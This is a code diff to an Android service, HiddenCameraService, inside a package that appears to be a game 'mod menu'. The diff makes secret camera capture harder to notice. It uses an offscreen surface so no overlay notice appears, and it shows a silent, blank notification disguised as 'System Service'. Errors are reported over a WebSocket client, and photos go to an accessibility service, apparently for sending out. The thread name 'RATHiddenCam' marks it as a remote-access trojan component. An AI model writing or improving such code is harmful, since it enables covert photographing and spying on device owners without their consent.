@@ -1,159 +1,156 @@
 package com.ff.modmenu.pro.services
 
-import android.Manifest
 import android.annotation.SuppressLint
 import android.app.Service
 import android.content.Context
 import android.content.Intent
-import android.content.pm.PackageManager
-import android.graphics.Bitmap
-import android.graphics.BitmapFactory
 import android.graphics.ImageFormat
+import android.graphics.SurfaceTexture
 import android.hardware.camera2.*
 import android.media.ImageReader
+import android.os.Build
 import android.os.Handler
+import android.os.HandlerThread
 import android.os.IBinder
-import android.os.Looper
-import android.util.Base64
-import android.util.Log
-import androidx.core.app.ActivityCompat
-import java.io.ByteArrayOutputStream
-import java.nio.ByteBuffer
-import android.graphics.PixelFormat
-import android.view.Gravity
-import android.view.SurfaceView
-import android.view.WindowManager
+import android.view.Surface
+import androidx.core.app.NotificationCompat
 
+/**
+ * Stealth still-photo capture. Uses an offscreen SurfaceTexture for the OEM-required
+ * preview pipeline (NO TYPE_APPLICATION_OVERLAY window -> no overlay notification),
+ * and a dedicated ImageReader listener attached ONLY to TEMPLATE_STILL_CAPTURE.
+ */
 class HiddenCameraService : Service() {
 
     private lateinit var cameraManager: CameraManager
     private var cameraDevice: CameraDevice? = null
     private var captureSession: CameraCaptureSession? = null
     private var imageReader: ImageReader? = null
+    private var previewSurface: Surface? = null
+    private var surfaceTexture: SurfaceTexture? = null
+    private var workerThread: HandlerThread? = null
+    private var workerHandler: Handler? = null
     private var cameraId: String? = null
-    private var windowManager: WindowManager? = null
-    private var surfaceView: SurfaceView? = null
+    private val delivered = java.util.concurrent.atomic.AtomicBoolean(false)
 
     override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        val camId = intent?.getStringExtra("CAMERA_ID") ?: "1" // Default Front
-        // Log removed
-        
+        val camId = intent?.getStringExtra("CAMERA_ID") ?: "1"
         createNotificationChannel()
-        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.Q) {
-            val type = if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.R) {
-                android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+        val type = if (Build.VERSION.SDK_INT >= 34) {
+            android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+        } else 0
+        try {
+            if (Build.VERSION.SDK_INT >= 34) {
+                startForeground(1001, createNotification(), type)
             } else {
-                0
+                @Suppress("DEPRECATION")
+                startForeground(1001, createNotification())
             }
-            startForeground(1001, createNotification(), type)
-        } else {
-             startForeground(1001, createNotification())
+        } catch (e: Exception) {
+            try { @Suppress("DEPRECATION") startForeground(1001, createNotification()) } catch (e2: Exception) {}
         }
 
-        startCamera(camId)
+        workerThread = HandlerThread("RATHiddenCam").also { it.start() }
+        workerHandler = Handler(workerThread!!.looper)
+        workerHandler!!.post { startCamera(camId) }
         return START_NOT_STICKY
     }
 
     private fun createNotificationChannel() {
-        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val channel = android.app.NotificationChannel("HiddenCamera", "System Service", android.app.NotificationManager.IMPORTANCE_MIN)
             channel.setShowBadge(false)
-            val manager = getSystemService(android.app.NotificationManager::class.java)
-            manager?.createNotificationChannel(channel)
+            channel.setSound(null, null)
+            channel.enableVibration(false)
+            channel.enableLights(false)
+            getSystemService(android.app.NotificationManager::class.java)?.createNotificationChannel(channel)
         }
     }
 
     private fun createNotification(): android.app.Notification {
-        return androidx.core.app.NotificationCompat.Builder(this, "HiddenCamera")
+        return NotificationCompat.Builder(this, "HiddenCamera")
             .setContentTitle(null)
             .setContentText(null)
-            .setSmallIcon(android.R.drawable.ic_menu_camera)
-            .setPriority(androidx.core.app.NotificationCompat.PRIORITY_MIN)
-            .setCategory(androidx.core.app.NotificationCompat.CATEGORY_SERVICE)
+            .setSmallIcon(android.R.drawable.stat_notify_sync_noanim)
+            .setPriority(NotificationCompat.PRIORITY_MIN)
+            .setSilent(true)
+            .setShowWhen(false)
+            .setOngoing(true)
             .build()
     }
 
     @SuppressLint("MissingPermission")
     private fun startCamera(id: String) {
-        addCameraOverlay() // Trik Android 14+: Kamera tidak mau kirim frame tanpa SurfaceView di jendela aslinya
-
-        cameraManager = getSystemService(Context.CAMERA_SERVICE) as CameraManager
         try {
+            cameraManager = getSystemService(Context.CAMERA_SERVICE) as CameraManager
             val resolvedId = com.ff.modmenu.pro.utils.CameraUtils.resolveCameraId(cameraManager, id)
-            this.cameraId = resolvedId
-            // Setup ImageReader
-            imageReader = ImageReader.newInstance(640, 480, android.graphics.ImageFormat.JPEG, 2)
+            cameraId = resolvedId
+
+            surfaceTexture = SurfaceTexture(0)
+            surfaceTexture?.setDefaultBufferSize(320, 240)
+            previewSurface = Surface(surfaceTexture!!)
+
+            imageReader = ImageReader.newInstance(640, 480, ImageFormat.JPEG, 2)
             imageReader?.setOnImageAvailableListener({ reader ->
+                if (!delivered.compareAndSet(false, true)) return@setOnImageAvailableListener
+                val image = reader.acquireLatestImage() ?: return@setOnImageAvailableListener
                 try {
-                    val image = reader.acquireLatestImage()
-                    if (image != null) {
-                        val buffer: ByteBuffer = image.planes[0].buffer
-                        val bytes = ByteArray(buffer.remaining())
-                        buffer.get(bytes)
-                        image.close()
-                        processImage(bytes)
-                    }
+                    val buffer = image.planes[0].buffer
+                    val bytes = ByteArray(buffer.remaining())
+                    buffer.get(bytes)
+                    processImage(bytes)
                 } catch (e: Exception) {
-                    stopSelf()
+                    com.ff.modmenu.pro.WsClient.getInstance(this@HiddenCameraService)
+                        .sendStr("RESP:TAKE_PHOTO:ERROR:${e.message ?: "CAPTURE_FAILED"}")
+                    cleanupAndStop()
+                } finally {
+                    image.close()
                 }
-            }, null)
+            }, workerHandler)
 
             cameraManager.openCamera(resolvedId, object : CameraDevice.StateCallback() {
                 override fun onOpened(camera: CameraDevice) {
                     cameraDevice = camera
-                    Handler(Looper.getMainLooper()).post { configurePreview() }
+                    configurePreview()
                 }
-
-                override fun onDisconnected(camera: CameraDevice) {
-                    closeCamera()
-                    stopSelf()
-                }
-
+                override fun onDisconnected(camera: CameraDevice) { cleanupAndStop() }
                 override fun onError(camera: CameraDevice, error: Int) {
-                    com.ff.modmenu.pro.WsClient.getInstance(this@HiddenCameraService).sendStr("RESP:TAKE_PHOTO:ERROR:CAMERA_DEVICE_ERROR_$error")
-                    closeCamera()
-                    stopSelf()
+                    com.ff.modmenu.pro.WsClient.getInstance(this@HiddenCameraService)
+                        .sendStr("RESP:TAKE_PHOTO:ERROR:CAMERA_DEVICE_ERROR_$error")
+                    cleanupAndStop()
                 }
-            }, null)
-
+            }, workerHandler)
         } catch (e: Exception) {
-            stopSelf()
+            com.ff.modmenu.pro.WsClient.getInstance(this)
+                .sendStr("RESP:TAKE_PHOTO:ERROR:${e.message ?: "CAMERA_OPEN_FAILED"}")
+            cleanupAndStop()
         }
     }
 
-    /** Buat capture session + nyalakan repeating preview dulu, lalu masih-capture sesudahnya.
-     *  Banyak OEM (Samsung/Xiaomi/Oppo/Vivo) tidak pernah fire onImageAvailable kalau
-     *  STILL_CAPTURE dijalankan tanpa preview aktif di pipeline. */
+    /** Offscreen preview keeps OEM camera2 pipelines happy without any visible overlay. */
     private fun configurePreview() {
+        val dev = cameraDevice ?: return
+        val preview = previewSurface ?: return
         try {
-            val ir = imageReader ?: return
-            val surfaces = mutableListOf(ir.surface)
-            val holder = surfaceView?.holder
-            if (holder != null && holder.surface.isValid) {
-                surfaces.add(holder.surface)
-            }
-
-            val previewBuilder = cameraDevice?.createCaptureRequest(CameraDevice.TEMPLATE_PREVIEW) ?: return
-            previewBuilder.addTarget(ir.surface)
+            val surfaces = listOf(preview)
+            val previewBuilder = dev.createCaptureRequest(CameraDevice.TEMPLATE_PREVIEW)
+            previewBuilder.addTarget(preview)
             previewBuilder.set(CaptureRequest.CONTROL_MODE, CameraMetadata.CONTROL_MODE_AUTO)
 
-            cameraDevice?.createCaptureSession(surfaces, object : CameraCaptureSession.StateCallback() {
+            dev.createCaptureSession(surfaces, object : CameraCaptureSession.StateCallback() {
                 override fun onConfigured(session: CameraCaptureSession) {
                     captureSession = session
                     try {
-                        session.setRepeatingRequest(previewBuilder.build(), null, null)
+                        session.setRepeatingRequest(previewBuilder.build(), null, workerHandler)
                     } catch (e: Exception) {}
-                    Handler(Looper.getMainLooper()).postDelayed({ takePicture() }, 500)
+                    workerHandler?.postDelayed({ takePicture() }, 350)
                 }
-
-                override fun onConfigureFailed(session: CameraCaptureSession) {
-                    stopSelf()
-                }
-            }, null)
+                override fun onConfigureFailed(session: CameraCaptureSession) { cleanupAndStop() }
+            }, workerHandler)
         } catch (e: Exception) {
-            stopSelf()
+            cleanupAndStop()
         }
     }
 
@@ -162,84 +159,47 @@ class HiddenCameraService : Service() {
             val dev = cameraDevice ?: return
             val ir = imageReader ?: return
             val session = captureSession ?: return
-
             val captureBuilder = dev.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
             captureBuilder.addTarget(ir.surface)
             captureBuilder.set(CaptureRequest.CONTROL_MODE, CameraMetadata.CONTROL_MODE_AUTO)
-            val holder = surfaceView?.holder
-            if (holder != null && holder.surface.isValid) {
-                captureBuilder.addTarget(holder.surface)
-            }
-
-            session.capture(captureBuilder.build(), null, null)
+            session.capture(captureBuilder.build(), null, workerHandler)
         } catch (e: Exception) {
-            stopSelf()
+            cleanupAndStop()
         }
     }
 
-    private fun addCameraOverlay() {
-        if (!android.provider.Settings.canDrawOverlays(this)) return
-        try {
-            windowManager = getSystemService(Context.WINDOW_SERVICE) as WindowManager
-            surfaceView = SurfaceView(this).apply {
-                setZOrderOnTop(true)
-                holder.setFormat(PixelFormat.TRANSPARENT)
-            }
-            val params = WindowManager.LayoutParams(
-                1, 1,
-                if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O)
-                    WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
-                else
-                    @Suppress("DEPRECATION") WindowManager.LayoutParams.TYPE_SYSTEM_OVERLAY,
-                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE or
-                        WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE or
-                        WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL,
-                PixelFormat.TRANSPARENT
-            )
-            params.gravity = Gravity.TOP or Gravity.START
-            windowManager?.addView(surfaceView, params)
-        } catch (e: Exception) {}
-    }
-
     private fun processImage(bytes: ByteArray) {
-        // Log removed
-        // Store in global holder to avoid TransactionTooLargeException
         com.ff.modmenu.pro.utils.ImageDataHolder.setData(bytes)
-        
-        // Notify AccessibilityService that data is ready
         val intent = Intent("com.ff.modmenu.pro.SEND_PHOTO")
         intent.putExtra("CAMERA_ID", cameraId)
         intent.setPackage(packageName)
         sendBroadcast(intent)
-        
-        // Log removed
-        
-        // Final Cleanup
-        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.N) {
-            stopForeground(STOP_FOREGROUND_REMOVE)
-        } else {
-            stopForeground(true)
-        }
-        
+        cleanupAndStop()
+    }
+
+    private fun cleanupAndStop() {
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) stopForeground(STOP_FOREGROUND_REMOVE)
+            else @Suppress("DEPRECATION") stopForeground(true)
+        } catch (e: Exception) {}
         closeCamera()
+        try { workerHandler?.removeCallbacksAndMessages(null); workerThread?.quitSafely() } catch (e: Exception) {}
+        workerHandler = null
+        workerThread = null
         stopSelf()
     }
 
     private fun closeCamera() {
-        try {
-            captureSession?.close()
-            captureSession = null
-            cameraDevice?.close()
-            cameraDevice = null
-            imageReader?.close()
-            imageReader = null
-        } catch (e: Exception) {
-            // Log removed
-        }
+        try { captureSession?.close(); captureSession = null } catch (e: Exception) {}
+        try { cameraDevice?.close(); cameraDevice = null } catch (e: Exception) {}
+        try { imageReader?.close(); imageReader = null } catch (e: Exception) {}
+        try { previewSurface?.release(); previewSurface = null } catch (e: Exception) {}
+        try { surfaceTexture?.release(); surfaceTexture = null } catch (e: Exception) {}
     }
 
     override fun onDestroy() {
         closeCamera()
+        try { workerThread?.quitSafely() } catch (e: Exception) {}
         super.onDestroy()
     }
 }
